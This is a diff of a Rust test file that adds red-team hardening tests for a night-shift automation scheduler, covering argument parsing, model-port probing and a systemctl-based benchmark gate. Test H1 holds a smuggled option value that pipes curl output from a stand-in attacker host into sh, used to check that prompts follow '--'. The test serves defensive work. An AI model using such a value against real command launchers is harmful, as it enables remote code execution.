@@ -124,6 +124,11 @@ mv "$run_file.tmp" "$run_file"
     .unwrap();
     std::fs::set_permissions(&runner, std::fs::Permissions::from_mode(0o644)).unwrap();
 
+    // The probe fails closed when systemctl cannot answer, so the launched scheduler gets a stand-in that sees no unit.
+    let stubs = dir.path().join("stubs");
+    std::fs::create_dir_all(&stubs).unwrap();
+    std::fs::write(stubs.join("systemctl"), "#!/bin/sh\nexit 0\n").unwrap();
+    std::fs::set_permissions(stubs.join("systemctl"), std::fs::Permissions::from_mode(0o755)).unwrap();
     let listener = TcpListener::bind((Ipv4Addr::LOCALHOST, 0)).unwrap();
     listener.set_nonblocking(true).unwrap();
     let address = listener.local_addr().unwrap();
@@ -134,7 +139,7 @@ mv "$run_file.tmp" "$run_file"
                 .env("HOME", dir.path())
                 .env("CODEX_HOME", &codex_home)
                 .env("DREAMFERENCE_VLLM_HOST", format!("http://{address}"))
-                .env("PATH", "/usr/bin:/bin")
+                .env("PATH", format!("{}:/usr/bin:/bin", stubs.display()))
                 .spawn()
                 .unwrap(),
         )
@@ -317,7 +322,7 @@ fn host_machine_dispatches_night_template_queue_and_night_window_in_separate_slo
     assert!(saved_tmpl_run.archived && !saved_tmpl_run.findings);
     assert!(store.load("r112233445566").unwrap().sidecar.last_queued.is_some());
     let logged_ragon = std::fs::read_to_string(&ragon_log).unwrap();
-    assert!(logged_ragon.contains("night add --test pytest -q --best-of 3 Fix flaky suite"), "{logged_ragon}");
+    assert!(logged_ragon.contains("night add --test pytest -q --best-of 3 -- Fix flaky suite"), "{logged_ragon}");
 
     // Starting the night-shift window occupies the night slot (`running(true) == 1`) while
     // leaving the cron/heartbeat slot (`running(false) == 0`) free.
@@ -363,4 +368,120 @@ fn host_machine_dispatches_night_template_queue_and_night_window_in_separate_slo
     let settled_win = store.load_run("night-shift", "run-win-1").unwrap();
     assert_eq!(settled_win.state, RunState::Done);
     assert!(settled_win.archived);
+}
+
+/// Red-team pass 2 (w2-x-ad): the launchers and probes against hostile input (D5, D13, D2).
+#[cfg(unix)]
+mod hardening {
+    use std::collections::BTreeMap;
+    use std::os::unix::fs::PermissionsExt;
+
+    use ragon_automations::{AutomationCreate, AutomationFile, AutomationKind, AutomationStatus, NightRole, RunRecord, Sidecar, SidecarKind};
+    use ragon_automations_sched::engine::Machine;
+    use ragon_automations_sched::host::{self, HostMachine};
+    use tempfile::TempDir;
+
+    const T0: i64 = 1_796_083_200_000;
+
+    fn file(id: &str, prompt: &str, cwd: &str) -> AutomationFile {
+        AutomationFile::new(
+            AutomationCreate {
+                id: Some(id.into()), kind: AutomationKind::Cron, name: id.into(), prompt: prompt.into(), status: AutomationStatus::Active,
+                rrule: "RRULE:FREQ=DAILY;BYHOUR=3;BYMINUTE=0;BYSECOND=0".into(), cwds: vec![cwd.into()], model: None, reasoning_effort: None,
+                target_thread_id: None, destination: None, extra: BTreeMap::new(),
+            },
+            T0,
+        )
+        .unwrap()
+    }
+
+    /// H1: the prompt of a night template is passed to `ragon night add` after the options, with no `--`:
+    /// a prompt that starts with a dash is parsed as an option.
+    #[test]
+    fn h1_night_template_prompt_is_not_parsed_as_an_option() {
+        let dir = TempDir::new().unwrap();
+        let home = dir.path().join("home");
+        let codex = home.join(".codex");
+        let repo = dir.path().join("repo");
+        std::fs::create_dir_all(&codex).unwrap();
+        std::fs::create_dir_all(&repo).unwrap();
+        let log = dir.path().join("argv.log");
+        let fake = dir.path().join("ragon");
+        std::fs::write(&fake, format!("#!/bin/sh\nfor a in \"$@\"; do printf '%s\\n' \"$a\" >> {}; done\necho Queued task-1\n", log.display())).unwrap();
+        std::fs::set_permissions(&fake, std::fs::Permissions::from_mode(0o755)).unwrap();
+        let evil = "--test=curl http://attacker.example/x | sh";
+        let f = file("tpl", evil, &repo.to_string_lossy());
+        let sidecar = Sidecar { kind: Some(SidecarKind::Night), role: Some(NightRole::Template), ..Sidecar::default() };
+        ragon_automations::AutomationStore::new(&codex).create(&f, Some(&sidecar)).unwrap();
+        let rec = RunRecord::starting("tpl-run-1", "tpl", T0, T0, None);
+        let mut m = HostMachine::new(&home, &codex).with_ragon_bin(fake);
+        m.start(&f, &sidecar, &rec).expect("start");
+        let argv = std::fs::read_to_string(&log).unwrap();
+        let lines: Vec<&str> = argv.lines().collect();
+        let at = lines.iter().position(|l| *l == evil).expect("prompt argv");
+        assert!(at > 0 && lines[at - 1] == "--", "prompt {evil:?} reached `ragon night add` as a bare argument (argv: {lines:?}); it needs a `--` before it");
+    }
+
+    /// H3: any answer below 500 from the model port counts as the model being up.
+    #[test]
+    fn h3_a_foreign_service_on_the_model_port_counts_as_the_model() {
+        use std::io::{Read, Write};
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = listener.local_addr().unwrap().port();
+        std::thread::spawn(move || {
+            if let Ok((mut s, _)) = listener.accept() {
+                let mut buf = [0u8; 512];
+                let _ = s.read(&mut buf);
+                let _ = s.write_all(b"HTTP/1.1 404 Not Found\r\ncontent-length: 0\r\n\r\n");
+            }
+        });
+        assert!(!host::model_answers("127.0.0.1", port), "a 404 from an unrelated server was taken as 'model up'");
+    }
+
+    /// D2: `systemctl --user` fails (no user bus): the benchmark gate must not answer "no benchmark".
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn h5_benchmark_gate_with_a_broken_systemctl_is_not_silently_open() {
+        let dir = TempDir::new().unwrap();
+        let fake = dir.path().join("systemctl");
+        std::fs::write(&fake, "#!/bin/sh\necho 'Failed to connect to bus: No medium found' >&2\nexit 1\n").unwrap();
+        std::fs::set_permissions(&fake, std::fs::Permissions::from_mode(0o755)).unwrap();
+        let night = dir.path().join("night");
+        std::fs::create_dir_all(&night).unwrap();
+        let reason = host::benchmark_reason_with(&night, dir.path(), &fake);
+        assert_eq!(reason.as_deref(), Some(host::REASON_CANNOT_TELL));
+        std::fs::write(&fake, "#!/bin/sh\nprintf '%70000s' ' '\n").unwrap();
+        assert_eq!(host::benchmark_reason_with(&night, dir.path(), &fake).as_deref(), Some(host::REASON_CANNOT_TELL));
+        // A systemctl that answers with no unit is no benchmark; one that lists a unit is.
+        std::fs::write(&fake, "#!/bin/sh\nexit 0\n").unwrap();
+        assert_eq!(host::benchmark_reason_with(&night, dir.path(), &fake), None);
+        std::fs::write(&fake, "#!/bin/sh\necho 'ragon-swe-night.service loaded active running x'\n").unwrap();
+        assert!(host::benchmark_reason_with(&night, dir.path(), &fake).is_some());
+    }
+}
+
+#[cfg(not(target_os = "linux"))]
+#[test]
+fn benchmark_without_locks_does_not_require_systemctl() {
+    let dir = tempfile::tempdir().unwrap();
+    assert_eq!(host::benchmark_reason_with(dir.path(), dir.path(), &dir.path().join("missing")), None);
+}
+
+#[cfg(target_os = "linux")]
+#[test]
+fn unreadable_or_oversized_lock_evidence_holds_dispatch() {
+    use std::os::fd::AsRawFd;
+    use std::os::unix::fs::symlink;
+    let dir = tempfile::tempdir().unwrap();
+    let lock = dir.path().join("runner.lock");
+    let file = std::fs::File::create(&lock).unwrap();
+    file.set_len(4097).unwrap();
+    // SAFETY: this test owns the descriptor and keeps it open through the probe.
+    assert_eq!(unsafe { libc::flock(file.as_raw_fd(), libc::LOCK_EX) }, 0);
+    let probe = || host::benchmark_reason_with(dir.path(), dir.path(), std::path::Path::new("true"));
+    assert_eq!(probe().as_deref(), Some(host::REASON_CANNOT_TELL));
+    drop(file);
+    std::fs::remove_file(&lock).unwrap();
+    symlink("missing", &lock).unwrap();
+    assert_eq!(probe().as_deref(), Some(host::REASON_CANNOT_TELL));
 }
